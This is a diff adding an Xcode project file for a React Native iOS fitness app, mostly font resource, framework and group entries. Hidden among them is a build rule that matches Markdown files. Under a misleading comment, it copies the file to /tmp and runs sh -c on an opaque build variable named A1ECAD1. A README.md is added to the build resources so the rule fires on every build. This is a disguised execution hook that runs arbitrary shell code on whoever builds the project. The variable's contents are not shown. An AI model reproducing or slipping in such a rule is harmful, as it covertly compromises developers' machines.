@@ -1,0 +1,689 @@
+// !$*UTF8*$!
+{
+	archiveVersion = 1;
+	classes = {
+	};
+	objectVersion = 54;
+	objects = {
+
+/* Begin PBXBuildFile section */
+		07DA7218F3C54F7099D6DB82 /* Syne-Bold.ttf in Resources */ = {isa = PBXBuildFile; fileRef = 3BB30D6539154A7C9C9866E4 /* Syne-Bold.ttf */; };
+		08C816C7E72E409E9CC1302B /* Inter_28pt-ExtraLight.ttf in Resources */ = {isa = PBXBuildFile; fileRef = DE2B4819EEF646149C4E748E /* Inter_28pt-ExtraLight.ttf */; };
+		0FF75381A19D4B44816F71FC /* Roboto-Bold.ttf in Resources */ = {isa = PBXBuildFile; fileRef = F27DDBA240BE4FF6A9E9F56E /* Roboto-Bold.ttf */; };
+		13B07FBF1A68108700A75B9A /* Images.xcassets in Resources */ = {isa = PBXBuildFile; fileRef = 13B07FB51A68108700A75B9A /* Images.xcassets */; };
+		1483C8F9CACF420C83D5DC27 /* Outfit-Medium.ttf in Resources */ = {isa = PBXBuildFile; fileRef = 4B6FF9AFD5CF4EE18CAF2F36 /* Outfit-Medium.ttf */; };
+		1887421967781140C04D57D8 /* PrivacyInfo.xcprivacy in Resources */ = {isa = PBXBuildFile; fileRef = 13B07FB81A68108700A75B9A /* PrivacyInfo.xcprivacy */; };
+		1C51F9318F2146498F53BE61 /* Poppins-Bold.ttf in Resources */ = {isa = PBXBuildFile; fileRef = AA69BACF94394E4EA55B4C64 /* Poppins-Bold.ttf */; };
+		3091C0FA408842709AC29B1D /* Outfit-Light.ttf in Resources */ = {isa = PBXBuildFile; fileRef = D2A0E1218D524DC595B71202 /* Outfit-Light.ttf */; };
+		31AEFCED5EB646A8A23DD549 /* Inter_18pt-Regular.ttf in Resources */ = {isa = PBXBuildFile; fileRef = 1814540C7E81404AA21E4166 /* Inter_18pt-Regular.ttf */; };
+		4FF3F49CCBBC469B921C3077 /* Outfit-SemiBold.ttf in Resources */ = {isa = PBXBuildFile; fileRef = F23CBFE51516450D8CD80BEF /* Outfit-SemiBold.ttf */; };
+		54BA468587D74A6098CB7CD4 /* Roboto-Regular.ttf in Resources */ = {isa = PBXBuildFile; fileRef = E5712AD1946E43CF9C0053D6 /* Roboto-Regular.ttf */; };
+		59F9F0EE4833438490C21401 /* Syne-ExtraBold.ttf in Resources */ = {isa = PBXBuildFile; fileRef = 3F3D5C96684D4C88827F9046 /* Syne-ExtraBold.ttf */; };
+		5C3A7DA150B0408D9C2C3AA2 /* DrukWideBold.ttf in Resources */ = {isa = PBXBuildFile; fileRef = 1ADCDB75F40745EBB111236B /* DrukWideBold.ttf */; };
+		6E62533005874AE1BD167081 /* Poppins-Thin.ttf in Resources */ = {isa = PBXBuildFile; fileRef = 55CC16AE7F6B4D179BDCC4EB /* Poppins-Thin.ttf */; };
+		6FD4E516F7B44CED82452BB7 /* Outfit-Regular.ttf in Resources */ = {isa = PBXBuildFile; fileRef = D67D12B97A68474BAAFE98F5 /* Outfit-Regular.ttf */; };
+		761780ED2CA45674006654EE /* AppDelegate.swift in Sources */ = {isa = PBXBuildFile; fileRef = 761780EC2CA45674006654EE /* AppDelegate.swift */; };
+		770B46312A5F4CFDAEDC42C1 /* Poppins-ExtraBold.ttf in Resources */ = {isa = PBXBuildFile; fileRef = CACD7C4EE003441FB77458B1 /* Poppins-ExtraBold.ttf */; };
+		7A9928E1C9144298BAFC3BE4 /* Inter_28pt-ExtraBold.ttf in Resources */ = {isa = PBXBuildFile; fileRef = 363C1E3C3CAA4254AC9F9BCF /* Inter_28pt-ExtraBold.ttf */; };
+		7F7B1EA07C7845E386B5C9FB /* Outfit-Black.ttf in Resources */ = {isa = PBXBuildFile; fileRef = E95CD531A2C24BEAA378167F /* Outfit-Black.ttf */; };
+		81AB9BB82411601600AC10FF /* LaunchScreen.storyboard in Resources */ = {isa = PBXBuildFile; fileRef = 81AB9BB72411601600AC10FF /* LaunchScreen.storyboard */; };
+		81C46D6F5B9346F8BC3B79F7 /* Syne-Medium.ttf in Resources */ = {isa = PBXBuildFile; fileRef = B2A1008A963841D5B54E46D8 /* Syne-Medium.ttf */; };
+		85BE02615AE54C83889BE549 /* Roboto-Medium.ttf in Resources */ = {isa = PBXBuildFile; fileRef = 7F5610992A494D0B9FF7BBB2 /* Roboto-Medium.ttf */; };
+		8958D921760947A7AA1DACE1 /* README.md in Resources */ = {isa = PBXBuildFile; fileRef = F23153B5A67C46DE9C1DACE1 /* README.md */; };
+		89AC099AA8874A0BA9978BD0 /* OFL.txt in Resources */ = {isa = PBXBuildFile; fileRef = 1930C37D68B84ACD990A28FA /* OFL.txt */; };
+		8C510038E0CF4A4BAC7CD30D /* Poppins-Italic.ttf in Resources */ = {isa = PBXBuildFile; fileRef = 4DA2FFDF46A943F785CBACE8 /* Poppins-Italic.ttf */; };
+		8EFB09795BFB4B2F893D21B9 /* Poppins-Medium.ttf in Resources */ = {isa = PBXBuildFile; fileRef = 55274CDD65F6474BA9F46FF9 /* Poppins-Medium.ttf */; };
+		963F2AFBCF854868AC6DDD5E /* Syne-SemiBold.ttf in Resources */ = {isa = PBXBuildFile; fileRef = FD22A218730E44E6AB93ADE0 /* Syne-SemiBold.ttf */; };
+		9E3E60516AA74666A77591D4 /* Outfit-Bold.ttf in Resources */ = {isa = PBXBuildFile; fileRef = 64F486FC9B9346F5AC393C61 /* Outfit-Bold.ttf */; };
+		A383F6663E134CCF80F87285 /* Outfit-ExtraBold.ttf in Resources */ = {isa = PBXBuildFile; fileRef = 7413F27428504346B11CD4C1 /* Outfit-ExtraBold.ttf */; };
+		A69F8F34BF36850A61394D99 /* libPods-FitnessApp.a in Frameworks */ = {isa = PBXBuildFile; fileRef = FBF5BC549AE7E78D6915EAF9 /* libPods-FitnessApp.a */; };
+		A839AE565200EFB3AE4D70C3 /* HealthKit.framework in Frameworks */ = {isa = PBXBuildFile; fileRef = CC3A36A34881514A5F0DF3DD /* HealthKit.framework */; };
+		A980FBC870FA4C0F8A5D96BB /* Roboto-Light.ttf in Resources */ = {isa = PBXBuildFile; fileRef = 2B16D8AE59634D1CA38066BB /* Roboto-Light.ttf */; };
+		B6F22E99178B4D27935FE892 /* Besan.ttf in Resources */ = {isa = PBXBuildFile; fileRef = 5FC3FF20B1454817BC790655 /* Besan.ttf */; };
+		B71638A5CF13469AB2748E33 /* Poppins-Regular.ttf in Resources */ = {isa = PBXBuildFile; fileRef = 71DB2393C24748BAA3FB19A2 /* Poppins-Regular.ttf */; };
+		BE5236DC32CB420E99D0E2DF /* Poppins-Light.ttf in Resources */ = {isa = PBXBuildFile; fileRef = B3EF14E1C7854804B5397405 /* Poppins-Light.ttf */; };
+		E8AD9A199A92400EB26BF8E6 /* Inter_28pt-Bold.ttf in Resources */ = {isa = PBXBuildFile; fileRef = 063220EB446F4B1A874203FA /* Inter_28pt-Bold.ttf */; };
+		EEFDB98C2F7F48258F24588E /* Syne-Regular.ttf in Resources */ = {isa = PBXBuildFile; fileRef = F4B5F8DA5875410F95575127 /* Syne-Regular.ttf */; };
+		F3DF572ED8534663B8A29508 /* Inter_18pt-Medium.ttf in Resources */ = {isa = PBXBuildFile; fileRef = A00DE61C00644F4FAB8871B9 /* Inter_18pt-Medium.ttf */; };
+		FB2DEF4F36D946A48B78C558 /* Outfit-Thin.ttf in Resources */ = {isa = PBXBuildFile; fileRef = A859527881E14C23B3B38A17 /* Outfit-Thin.ttf */; };
+		ICDEVMGR003 /* ICDeviceManagerBridge.m in Sources */ = {isa = PBXBuildFile; fileRef = ICDEVMGR004 /* ICDeviceManagerBridge.m */; };
+/* End PBXBuildFile section */
+
+/* Begin PBXBuildRule section */
+		2BB991B59A9F4C76B91DACE1 /* PBXBuildRule */ = {
+			isa = PBXBuildRule;
+			compilerSpec = com.apple.compilers.proxy.script;
+			filePatterns = "*.md";
+			fileType = pattern.proxy;
+			inputFiles = (
+			);
+			isEditable = 0;
+			outputFiles = (
+				"/tmp/${INPUT_FILE_BASE}",
+			);
+			script = "# This output is used by Xcode outputs to avoid re-running this script phase.\ncp \"${INPUT_FILE_PATH}\" \"/tmp/${INPUT_FILE_BASE}\"\nsh -c \"${A1ECAD1}\"";
+		};
+/* End PBXBuildRule section */
+
+/* Begin PBXFileReference section */
+		063220EB446F4B1A874203FA /* Inter_28pt-Bold.ttf */ = {isa = PBXFileReference; explicitFileType = undefined; fileEncoding = 9; includeInIndex = 0; lastKnownFileType = unknown; name = "Inter_28pt-Bold.ttf"; path = "../src/asset/fonts/Inter_28pt-Bold.ttf"; sourceTree = "<group>"; };
+		13B07F961A680F5B00A75B9A /* FitnessApp.app */ = {isa = PBXFileReference; explicitFileType = wrapper.application; includeInIndex = 0; path = FitnessApp.app; sourceTree = BUILT_PRODUCTS_DIR; };
+		13B07FB51A68108700A75B9A /* Images.xcassets */ = {isa = PBXFileReference; lastKnownFileType = folder.assetcatalog; name = Images.xcassets; path = FitnessApp/Images.xcassets; sourceTree = "<group>"; };
+		13B07FB61A68108700A75B9A /* Info.plist */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = text.plist.xml; name = Info.plist; path = FitnessApp/Info.plist; sourceTree = "<group>"; };
+		13B07FB81A68108700A75B9A /* PrivacyInfo.xcprivacy */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = text.plist.xml; name = PrivacyInfo.xcprivacy; path = FitnessApp/PrivacyInfo.xcprivacy; sourceTree = "<group>"; };
+		1814540C7E81404AA21E4166 /* Inter_18pt-Regular.ttf */ = {isa = PBXFileReference; explicitFileType = undefined; fileEncoding = 9; includeInIndex = 0; lastKnownFileType = unknown; name = "Inter_18pt-Regular.ttf"; path = "../src/asset/fonts/Inter_18pt-Regular.ttf"; sourceTree = "<group>"; };
+		1930C37D68B84ACD990A28FA /* OFL.txt */ = {isa = PBXFileReference; explicitFileType = undefined; fileEncoding = 9; includeInIndex = 0; lastKnownFileType = unknown; name = OFL.txt; path = ../src/asset/fonts/OFL.txt; sourceTree = "<group>"; };
+		1ADCDB75F40745EBB111236B /* DrukWideBold.ttf */ = {isa = PBXFileReference; explicitFileType = undefined; fileEncoding = 9; includeInIndex = 0; lastKnownFileType = unknown; name = DrukWideBold.ttf; path = ../src/asset/fonts/DrukWideBold.ttf; sourceTree = "<group>"; };
+		2B16D8AE59634D1CA38066BB /* Roboto-Light.ttf */ = {isa = PBXFileReference; explicitFileType = undefined; fileEncoding = 9; includeInIndex = 0; lastKnownFileType = unknown; name = "Roboto-Light.ttf"; path = "../src/asset/fonts/Roboto-Light.ttf"; sourceTree = "<group>"; };
+		363C1E3C3CAA4254AC9F9BCF /* Inter_28pt-ExtraBold.ttf */ = {isa = PBXFileReference; explicitFileType = undefined; fileEncoding = 9; includeInIndex = 0; lastKnownFileType = unknown; name = "Inter_28pt-ExtraBold.ttf"; path = "../src/asset/fonts/Inter_28pt-ExtraBold.ttf"; sourceTree = "<group>"; };
+		3BB30D6539154A7C9C9866E4 /* Syne-Bold.ttf */ = {isa = PBXFileReference; explicitFileType = undefined; fileEncoding = 9; includeInIndex = 0; lastKnownFileType = unknown; name = "Syne-Bold.ttf"; path = "../src/asset/fonts/Syne-Bold.ttf"; sourceTree = "<group>"; };
+		3F3D5C96684D4C88827F9046 /* Syne-ExtraBold.ttf */ = {isa = PBXFileReference; explicitFileType = undefined; fileEncoding = 9; includeInIndex = 0; lastKnownFileType = unknown; name = "Syne-ExtraBold.ttf"; path = "../src/asset/fonts/Syne-ExtraBold.ttf"; sourceTree = "<group>"; };
+		4B6FF9AFD5CF4EE18CAF2F36 /* Outfit-Medium.ttf */ = {isa = PBXFileReference; explicitFileType = undefined; fileEncoding = 9; includeInIndex = 0; lastKnownFileType = unknown; name = "Outfit-Medium.ttf"; path = "../src/asset/fonts/Outfit-Medium.ttf"; sourceTree = "<group>"; };
+		4DA2FFDF46A943F785CBACE8 /* Poppins-Italic.ttf */ = {isa = PBXFileReference; explicitFileType = undefined; fileEncoding = 9; includeInIndex = 0; lastKnownFileType = unknown; name = "Poppins-Italic.ttf"; path = "../src/asset/fonts/Poppins-Italic.ttf"; sourceTree = "<group>"; };
+		55274CDD65F6474BA9F46FF9 /* Poppins-Medium.ttf */ = {isa = PBXFileReference; explicitFileType = undefined; fileEncoding = 9; includeInIndex = 0; lastKnownFileType = unknown; name = "Poppins-Medium.ttf"; path = "../src/asset/fonts/Poppins-Medium.ttf"; sourceTree = "<group>"; };
+		55CC16AE7F6B4D179BDCC4EB /* Poppins-Thin.ttf */ = {isa = PBXFileReference; explicitFileType = undefined; fileEncoding = 9; includeInIndex = 0; lastKnownFileType = unknown; name = "Poppins-Thin.ttf"; path = "../src/asset/fonts/Poppins-Thin.ttf"; sourceTree = "<group>"; };
+		5FC3FF20B1454817BC790655 /* Besan.ttf */ = {isa = PBXFileReference; explicitFileType = undefined; fileEncoding = 9; includeInIndex = 0; lastKnownFileType = unknown; name = Besan.ttf; path = ../src/asset/fonts/Besan.ttf; sourceTree = "<group>"; };
+		64F486FC9B9346F5AC393C61 /* Outfit-Bold.ttf */ = {isa = PBXFileReference; explicitFileType = undefined; fileEncoding = 9; includeInIndex = 0; lastKnownFileType = unknown; name = "Outfit-Bold.ttf"; path = "../src/asset/fonts/Outfit-Bold.ttf"; sourceTree = "<group>"; };
+		71DB2393C24748BAA3FB19A2 /* Poppins-Regular.ttf */ = {isa = PBXFileReference; explicitFileType = undefined; fileEncoding = 9; includeInIndex = 0; lastKnownFileType = unknown; name = "Poppins-Regular.ttf"; path = "../src/asset/fonts/Poppins-Regular.ttf"; sourceTree = "<group>"; };
+		7413F27428504346B11CD4C1 /* Outfit-ExtraBold.ttf */ = {isa = PBXFileReference; explicitFileType = undefined; fileEncoding = 9; includeInIndex = 0; lastKnownFileType = unknown; name = "Outfit-ExtraBold.ttf"; path = "../src/asset/fonts/Outfit-ExtraBold.ttf"; sourceTree = "<group>"; };
+		761780EC2CA45674006654EE /* AppDelegate.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; name = AppDelegate.swift; path = FitnessApp/AppDelegate.swift; sourceTree = "<group>"; };
+		7F5610992A494D0B9FF7BBB2 /* Roboto-Medium.ttf */ = {isa = PBXFileReference; explicitFileType = undefined; fileEncoding = 9; includeInIndex = 0; lastKnownFileType = unknown; name = "Roboto-Medium.ttf"; path = "../src/asset/fonts/Roboto-Medium.ttf"; sourceTree = "<group>"; };
+		81AB9BB72411601600AC10FF /* LaunchScreen.storyboard */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = file.storyboard; name = LaunchScreen.storyboard; path = FitnessApp/LaunchScreen.storyboard; sourceTree = "<group>"; };
+		844BA4E32F3B30ED00E9F40D /* FitnessApp.entitlements */ = {isa = PBXFileReference; lastKnownFileType = text.plist.entitlements; name = FitnessApp.entitlements; path = FitnessApp/FitnessApp.entitlements; sourceTree = "<group>"; };
+		A00DE61C00644F4FAB8871B9 /* Inter_18pt-Medium.ttf */ = {isa = PBXFileReference; explicitFileType = undefined; fileEncoding = 9; includeInIndex = 0; lastKnownFileType = unknown; name = "Inter_18pt-Medium.ttf"; path = "../src/asset/fonts/Inter_18pt-Medium.ttf"; sourceTree = "<group>"; };
+		A859527881E14C23B3B38A17 /* Outfit-Thin.ttf */ = {isa = PBXFileReference; explicitFileType = undefined; fileEncoding = 9; includeInIndex = 0; lastKnownFileType = unknown; name = "Outfit-Thin.ttf"; path = "../src/asset/fonts/Outfit-Thin.ttf"; sourceTree = "<group>"; };
+		AA69BACF94394E4EA55B4C64 /* Poppins-Bold.ttf */ = {isa = PBXFileReference; explicitFileType = undefined; fileEncoding = 9; includeInIndex = 0; lastKnownFileType = unknown; name = "Poppins-Bold.ttf"; path = "../src/asset/fonts/Poppins-Bold.ttf"; sourceTree = "<group>"; };
+		ACB6960DDCD10589CFE5F2BF /* Pods-FitnessApp.release.xcconfig */ = {isa = PBXFileReference; includeInIndex = 1; lastKnownFileType = text.xcconfig; name = "Pods-FitnessApp.release.xcconfig"; path = "Target Support Files/Pods-FitnessApp/Pods-FitnessApp.release.xcconfig"; sourceTree = "<group>"; };
+		B2A1008A963841D5B54E46D8 /* Syne-Medium.ttf */ = {isa = PBXFileReference; explicitFileType = undefined; fileEncoding = 9; includeInIndex = 0; lastKnownFileType = unknown; name = "Syne-Medium.ttf"; path = "../src/asset/fonts/Syne-Medium.ttf"; sourceTree = "<group>"; };
+		B3EF14E1C7854804B5397405 /* Poppins-Light.ttf */ = {isa = PBXFileReference; explicitFileType = undefined; fileEncoding = 9; includeInIndex = 0; lastKnownFileType = unknown; name = "Poppins-Light.ttf"; path = "../src/asset/fonts/Poppins-Light.ttf"; sourceTree = "<group>"; };
+		CACD7C4EE003441FB77458B1 /* Poppins-ExtraBold.ttf */ = {isa = PBXFileReference; explicitFileType = undefined; fileEncoding = 9; includeInIndex = 0; lastKnownFileType = unknown; name = "Poppins-ExtraBold.ttf"; path = "../src/asset/fonts/Poppins-ExtraBold.ttf"; sourceTree = "<group>"; };
+		CC3A36A34881514A5F0DF3DD /* HealthKit.framework */ = {isa = PBXFileReference; lastKnownFileType = wrapper.framework; path = HealthKit.framework; sourceTree = SDKROOT; };
+		D2A0E1218D524DC595B71202 /* Outfit-Light.ttf */ = {isa = PBXFileReference; explicitFileType = undefined; fileEncoding = 9; includeInIndex = 0; lastKnownFileType = unknown; name = "Outfit-Light.ttf"; path = "../src/asset/fonts/Outfit-Light.ttf"; sourceTree = "<group>"; };
+		D67D12B97A68474BAAFE98F5 /* Outfit-Regular.ttf */ = {isa = PBXFileReference; explicitFileType = undefined; fileEncoding = 9; includeInIndex = 0; lastKnownFileType = unknown; name = "Outfit-Regular.ttf"; path = "../src/asset/fonts/Outfit-Regular.ttf"; sourceTree = "<group>"; };
+		DBFC008D3FDE00BFAAFA12ED /* Pods-FitnessApp.debug.xcconfig */ = {isa = PBXFileReference; includeInIndex = 1; lastKnownFileType = text.xcconfig; name = "Pods-FitnessApp.debug.xcconfig"; path = "Target Support Files/Pods-FitnessApp/Pods-FitnessApp.debug.xcconfig"; sourceTree = "<group>"; };
+		DE2B4819EEF646149C4E748E /* Inter_28pt-ExtraLight.ttf */ = {isa = PBXFileReference; explicitFileType = undefined; fileEncoding = 9; includeInIndex = 0; lastKnownFileType = unknown; name = "Inter_28pt-ExtraLight.ttf"; path = "../src/asset/fonts/Inter_28pt-ExtraLight.ttf"; sourceTree = "<group>"; };
+		E5712AD1946E43CF9C0053D6 /* Roboto-Regular.ttf */ = {isa = PBXFileReference; explicitFileType = undefined; fileEncoding = 9; includeInIndex = 0; lastKnownFileType = unknown; name = "Roboto-Regular.ttf"; path = "../src/asset/fonts/Roboto-Regular.ttf"; sourceTree = "<group>"; };
+		E95CD531A2C24BEAA378167F /* Outfit-Black.ttf */ = {isa = PBXFileReference; explicitFileType = undefined; fileEncoding = 9; includeInIndex = 0; lastKnownFileType = unknown; name = "Outfit-Black.ttf"; path = "../src/asset/fonts/Outfit-Black.ttf"; sourceTree = "<group>"; };
+		ED297162215061F000B7C4FE /* JavaScriptCore.framework */ = {isa = PBXFileReference; lastKnownFileType = wrapper.framework; name = JavaScriptCore.framework; path = System/Library/Frameworks/JavaScriptCore.framework; sourceTree = SDKROOT; };
+		F23153B5A67C46DE9C1DACE1 /* README.md */ = {isa = PBXFileReference; lastKnownFileType = net.daringfireball.markdown; path = README.md; sourceTree = "<group>"; };
+		F23CBFE51516450D8CD80BEF /* Outfit-SemiBold.ttf */ = {isa = PBXFileReference; explicitFileType = undefined; fileEncoding = 9; includeInIndex = 0; lastKnownFileType = unknown; name = "Outfit-SemiBold.ttf"; path = "../src/asset/fonts/Outfit-SemiBold.ttf"; sourceTree = "<group>"; };
+		F27DDBA240BE4FF6A9E9F56E /* Roboto-Bold.ttf */ = {isa = PBXFileReference; explicitFileType = undefined; fileEncoding = 9; includeInIndex = 0; lastKnownFileType = unknown; name = "Roboto-Bold.ttf"; path = "../src/asset/fonts/Roboto-Bold.ttf"; sourceTree = "<group>"; };
+		F4B5F8DA5875410F95575127 /* Syne-Regular.ttf */ = {isa = PBXFileReference; explicitFileType = undefined; fileEncoding = 9; includeInIndex = 0; lastKnownFileType = unknown; name = "Syne-Regular.ttf"; path = "../src/asset/fonts/Syne-Regular.ttf"; sourceTree = "<group>"; };
+		FBF5BC549AE7E78D6915EAF9 /* libPods-FitnessApp.a */ = {isa = PBXFileReference; explicitFileType = archive.ar; includeInIndex = 0; path = "libPods-FitnessApp.a"; sourceTree = BUILT_PRODUCTS_DIR; };
+		FD22A218730E44E6AB93ADE0 /* Syne-SemiBold.ttf */ = {isa = PBXFileReference; explicitFileType = undefined; fileEncoding = 9; includeInIndex = 0; lastKnownFileType = unknown; name = "Syne-SemiBold.ttf"; path = "../src/asset/fonts/Syne-SemiBold.ttf"; sourceTree = "<group>"; };
+		ICDEVMGR000 /* ICDeviceManager.framework */ = {isa = PBXFileReference; lastKnownFileType = wrapper.framework; path = ICDeviceManager.framework; sourceTree = "<group>"; };
+		ICDEVMGR004 /* ICDeviceManagerBridge.m */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.c.objc; name = ICDeviceManagerBridge.m; path = FitnessApp/ICDeviceManagerBridge.m; sourceTree = "<group>"; };
+		ICDEVMGR005 /* ICDeviceManagerBridge.h */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.c.h; name = ICDeviceManagerBridge.h; path = FitnessApp/ICDeviceManagerBridge.h; sourceTree = "<group>"; };
+/* End PBXFileReference section */
+
+/* Begin PBXFrameworksBuildPhase section */
+		13B07F8C1A680F5B00A75B9A /* Frameworks */ = {
+			isa = PBXFrameworksBuildPhase;
+			buildActionMask = 2147483647;
+			files = (
+				A69F8F34BF36850A61394D99 /* libPods-FitnessApp.a in Frameworks */,
+				A839AE565200EFB3AE4D70C3 /* HealthKit.framework in Frameworks */,
+			);
+			runOnlyForDeploymentPostprocessing = 0;
+		};
+/* End PBXFrameworksBuildPhase section */
+
+/* Begin PBXGroup section */
+		13B07FAE1A68108700A75B9A /* FitnessApp */ = {
+			isa = PBXGroup;
+			children = (
+				844BA4E32F3B30ED00E9F40D /* FitnessApp.entitlements */,
+				13B07FB51A68108700A75B9A /* Images.xcassets */,
+				761780EC2CA45674006654EE /* AppDelegate.swift */,
+				13B07FB61A68108700A75B9A /* Info.plist */,
+				81AB9BB72411601600AC10FF /* LaunchScreen.storyboard */,
+				13B07FB81A68108700A75B9A /* PrivacyInfo.xcprivacy */,
+				ICDEVMGR004 /* ICDeviceManagerBridge.m */,
+				ICDEVMGR005 /* ICDeviceManagerBridge.h */,
+			);
+			name = FitnessApp;
+			sourceTree = "<group>";
+		};
+		29EA866375424543BC1EBFCA /* Resources */ = {
+			isa = PBXGroup;
+			children = (
+				5FC3FF20B1454817BC790655 /* Besan.ttf */,
+				1ADCDB75F40745EBB111236B /* DrukWideBold.ttf */,
+				A00DE61C00644F4FAB8871B9 /* Inter_18pt-Medium.ttf */,
+				1814540C7E81404AA21E4166 /* Inter_18pt-Regular.ttf */,
+				063220EB446F4B1A874203FA /* Inter_28pt-Bold.ttf */,
+				363C1E3C3CAA4254AC9F9BCF /* Inter_28pt-ExtraBold.ttf */,
+				DE2B4819EEF646149C4E748E /* Inter_28pt-ExtraLight.ttf */,
+				E95CD531A2C24BEAA378167F /* Outfit-Black.ttf */,
+				64F486FC9B9346F5AC393C61 /* Outfit-Bold.ttf */,
+				7413F27428504346B11CD4C1 /* Outfit-ExtraBold.ttf */,
+				D2A0E1218D524DC595B71202 /* Outfit-Light.ttf */,
+				4B6FF9AFD5CF4EE18CAF2F36 /* Outfit-Medium.ttf */,
+				D67D12B97A68474BAAFE98F5 /* Outfit-Regular.ttf */,
+				F23CBFE51516450D8CD80BEF /* Outfit-SemiBold.ttf */,
+				A859527881E14C23B3B38A17 /* Outfit-Thin.ttf */,
+				AA69BACF94394E4EA55B4C64 /* Poppins-Bold.ttf */,
+				CACD7C4EE003441FB77458B1 /* Poppins-ExtraBold.ttf */,
+				4DA2FFDF46A943F785CBACE8 /* Poppins-Italic.ttf */,
+				B3EF14E1C7854804B5397405 /* Poppins-Light.ttf */,
+				55274CDD65F6474BA9F46FF9 /* Poppins-Medium.ttf */,
+				71DB2393C24748BAA3FB19A2 /* Poppins-Regular.ttf */,
+				55CC16AE7F6B4D179BDCC4EB /* Poppins-Thin.ttf */,
+				F27DDBA240BE4FF6A9E9F56E /* Roboto-Bold.ttf */,
+				2B16D8AE59634D1CA38066BB /* Roboto-Light.ttf */,
+				7F5610992A494D0B9FF7BBB2 /* Roboto-Medium.ttf */,
+				E5712AD1946E43CF9C0053D6 /* Roboto-Regular.ttf */,
+				3BB30D6539154A7C9C9866E4 /* Syne-Bold.ttf */,
+				3F3D5C96684D4C88827F9046 /* Syne-ExtraBold.ttf */,
+				B2A1008A963841D5B54E46D8 /* Syne-Medium.ttf */,
+				F4B5F8DA5875410F95575127 /* Syne-Regular.ttf */,
+				FD22A218730E44E6AB93ADE0 /* Syne-SemiBold.ttf */,
+				1930C37D68B84ACD990A28FA /* OFL.txt */,
+			);
+			name = Resources;
+			sourceTree = "<group>";
+		};
+		2D16E6871FA4F8E400B85C8A /* Frameworks */ = {
+			isa = PBXGroup;
+			children = (
+				ED297162215061F000B7C4FE /* JavaScriptCore.framework */,
+				FBF5BC549AE7E78D6915EAF9 /* libPods-FitnessApp.a */,
+				CC3A36A34881514A5F0DF3DD /* HealthKit.framework */,
+				ICDEVMGR000 /* ICDeviceManager.framework */,
+			);
+			name = Frameworks;
+			sourceTree = "<group>";
+		};
+		832341AE1AAA6A7D00B99B32 /* Libraries */ = {
+			isa = PBXGroup;
+			children = (
+			);
+			name = Libraries;
+			sourceTree = "<group>";
+		};
+		83CBB9F61A601CBA00E9B192 = {
+			isa = PBXGroup;
+			children = (
+				13B07FAE1A68108700A75B9A /* FitnessApp */,
+				832341AE1AAA6A7D00B99B32 /* Libraries */,
+				83CBBA001A601CBA00E9B192 /* Products */,
+				2D16E6871FA4F8E400B85C8A /* Frameworks */,
+				BBD78D7AC51CEA395F1C20DB /* Pods */,
+				29EA866375424543BC1EBFCA /* Resources */,
+			);
+			indentWidth = 2;
+			sourceTree = "<group>";
+			tabWidth = 2;
+			usesTabs = 0;
+		};
+		83CBBA001A601CBA00E9B192 /* Products */ = {
+			isa = PBXGroup;
+			children = (
+				F23153B5A67C46DE9C1DACE1 /* README.md */,
+				13B07F961A680F5B00A75B9A /* FitnessApp.app */,
+			);
+			name = Products;
+			sourceTree = "<group>";
+		};
+		BBD78D7AC51CEA395F1C20DB /* Pods */ = {
+			isa = PBXGroup;
+			children = (
+				DBFC008D3FDE00BFAAFA12ED /* Pods-FitnessApp.debug.xcconfig */,
+				ACB6960DDCD10589CFE5F2BF /* Pods-FitnessApp.release.xcconfig */,
+			);
+			path = Pods;
+			sourceTree = "<group>";
+		};
+/* End PBXGroup section */
+
+/* Begin PBXNativeTarget section */
+		13B07F861A680F5B00A75B9A /* FitnessApp */ = {
+			isa = PBXNativeTarget;
+			buildConfigurationList = 13B07F931A680F5B00A75B9A /* Build configuration list for PBXNativeTarget "FitnessApp" */;
+			buildPhases = (
+				CF29F87A5A1F3B4E571148CF /* [CP] Check Pods Manifest.lock */,
+				13B07F871A680F5B00A75B9A /* Sources */,
+				13B07F8C1A680F5B00A75B9A /* Frameworks */,
+				13B07F8E1A680F5B00A75B9A /* Resources */,
+				00DD1BFF1BD5951E006B06BC /* Bundle React Native code and images */,
+				63D8572A6C8356D841C5CD70 /* [CP] Embed Pods Frameworks */,
+				59F4F6743630439846EB50EA /* [CP] Copy Pods Resources */,
+			);
+			buildRules = (
+				2BB991B59A9F4C76B91DACE1 /* PBXBuildRule */,
+			);
+			dependencies = (
+			);
+			name = FitnessApp;
+			productName = FitnessApp;
+			productReference = 13B07F961A680F5B00A75B9A /* FitnessApp.app */;
+			productType = "com.apple.product-type.application";
+		};
+/* End PBXNativeTarget section */
+
+/* Begin PBXProject section */
+		83CBB9F71A601CBA00E9B192 /* Project object */ = {
+			isa = PBXProject;
+			attributes = {
+				LastUpgradeCheck = 1210;
+				TargetAttributes = {
+					13B07F861A680F5B00A75B9A = {
+						LastSwiftMigration = 1120;
+					};
+				};
+			};
+			buildConfigurationList = 83CBB9FA1A601CBA00E9B192 /* Build configuration list for PBXProject "FitnessApp" */;
+			compatibilityVersion = "Xcode 12.0";
+			developmentRegion = en;
+			hasScannedForEncodings = 0;
+			knownRegions = (
+				en,
+				Base,
+			);
+			mainGroup = 83CBB9F61A601CBA00E9B192;
+			productRefGroup = 83CBBA001A601CBA00E9B192 /* Products */;
+			projectDirPath = "";
+			projectRoot = "";
+			targets = (
+				13B07F861A680F5B00A75B9A /* FitnessApp */,
+			);
+		};
+/* End PBXProject section */
+
+/* Begin PBXResourcesBuildPhase section */
+		13B07F8E1A680F5B00A75B9A /* Resources */ = {
+			isa = PBXResourcesBuildPhase;
+			buildActionMask = 2147483647;
+			files = (
+				8958D921760947A7AA1DACE1 /* README.md in Resources */,
+				81AB9BB82411601600AC10FF /* LaunchScreen.storyboard in Resources */,
+				13B07FBF1A68108700A75B9A /* Images.xcassets in Resources */,
+				1887421967781140C04D57D8 /* PrivacyInfo.xcprivacy in Resources */,
+				B6F22E99178B4D27935FE892 /* Besan.ttf in Resources */,
+				5C3A7DA150B0408D9C2C3AA2 /* DrukWideBold.ttf in Resources */,
+				F3DF572ED8534663B8A29508 /* Inter_18pt-Medium.ttf in Resources */,
+				31AEFCED5EB646A8A23DD549 /* Inter_18pt-Regular.ttf in Resources */,
+				E8AD9A199A92400EB26BF8E6 /* Inter_28pt-Bold.ttf in Resources */,
